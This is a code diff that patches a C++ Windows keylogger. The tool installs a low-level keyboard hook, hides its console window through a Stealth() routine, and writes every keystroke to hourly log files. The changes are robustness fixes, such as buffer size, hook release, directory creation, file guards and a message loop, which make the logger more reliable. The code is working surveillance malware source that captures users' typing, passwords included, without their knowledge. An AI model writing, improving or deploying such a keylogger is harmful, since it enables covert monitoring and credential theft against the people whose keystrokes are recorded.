@@ -1,5 +1,6 @@
 #define UNICODE
 #include <Windows.h>
+#include <direct.h>
 #include <cstring>
 #include <cstdio>
 #include <fstream>
@@ -7,6 +8,10 @@
 #include <sstream>
 #include <time.h>
 #include <map>
+
+#ifndef SM_SYSTEMDOCKED
+#define SM_SYSTEMDOCKED 0x2004
+#endif
 
 // defines whether the window is visible or not
 // should be solved with makefile, not in this file
@@ -64,7 +69,7 @@ KBDLLHOOKSTRUCT kbdStruct;
 int Save(int key_stroke);
 std::ofstream output_file;
 
-char output_filename[32];
+char output_filename[64];
 int cur_hour = -1;
 
 // This is the callback function. Consider it the event that is raised when, in this case,
@@ -104,9 +109,12 @@ void SetHook()
 
 void ReleaseHook()
 {
-	UnhookWindowsHookEx(_hook);
+	if (_hook)
+	{
+		UnhookWindowsHookEx(_hook);
+		_hook = NULL;
+	}
 }
-
 
 int Save(int key_stroke)
 {
@@ -153,9 +161,10 @@ int Save(int key_stroke)
 #elif FORMAT == 16
 	output << std::hex << "[" << key_stroke << ']';
 #else
-	if (keyname.find(key_stroke) != keyname.end())
+	auto it = keyname.find(key_stroke);
+	if (it != keyname.end())
 	{
-		output << keyname.at(key_stroke);
+		output << it->second;
 	}
 	else
 	{
@@ -171,34 +180,40 @@ int Save(int key_stroke)
 		}
 
 		// map virtual key according to keyboard layout
-		key = MapVirtualKeyExA(key_stroke, MAPVK_VK_TO_CHAR, layout);
+		key = static_cast<char>(MapVirtualKeyExA(key_stroke, MAPVK_VK_TO_CHAR, layout));
 
 		// tolower converts it to lowercase properly
 		if (!lowercase)
 		{
-			key = tolower(key);
+			key = static_cast<char>(tolower(static_cast<unsigned char>(key)));
 		}
-		output << char(key);
+		output << key;
 	}
 #endif
 	// Determine current hour and base log file on that
 	// To avoid massive single logfile
 	if (cur_hour != tm_info.tm_hour) {
 		cur_hour = tm_info.tm_hour;
-		output_file.close();
+		if (output_file.is_open()) {
+			output_file.close();
+		}
+		CreateDirectoryA("logs", NULL);
 		strftime(output_filename, sizeof(output_filename), "logs/%Y-%m-%d__%H-%M-%S.log", &tm_info);
 		output_file.open(output_filename, std::ios_base::app);
 		std::cout << "Logging output to " << output_filename << std::endl;
 	}
 
 	// instead of opening and closing file handlers every time, keep file open and flush.
-	output_file << output.str();
-	output_file.flush();
+	if (output_file.is_open()) {
+		output_file << output.str();
+		output_file.flush();
+	}
 
 	std::cout << output.str();
 
 	return 0;
 }
+
 void Stealth()
 {
 #ifdef visible
@@ -214,8 +229,6 @@ void Stealth()
 // Function to check if the system is still booting up
 bool IsSystemBooting() 
 {
-// A workaround fix for missing definition of SM_SYSTEMDOCKED
-//	return GetSystemMetrics(0x2004) != 0;
 	return GetSystemMetrics(SM_SYSTEMDOCKED) != 0;
 }
 
@@ -236,10 +249,6 @@ int main()
 		std::cout << "Skipping boot metrics check.\n";
 	#endif
 
-	// This part of the program is reached once the system has 
-	// finished booting up aka when the while loop is broken 
-	// with the correct returned value.
-	
 	// Call the hook function and set the hook.
 	SetHook();
 
@@ -247,5 +256,13 @@ int main()
 	MSG msg;
 	while (GetMessage(&msg, NULL, 0, 0))
 	{
+		TranslateMessage(&msg);
+		DispatchMessage(&msg);
 	}
+
+	ReleaseHook();
+	if (output_file.is_open()) {
+		output_file.close();
+	}
+	return 0;
 }
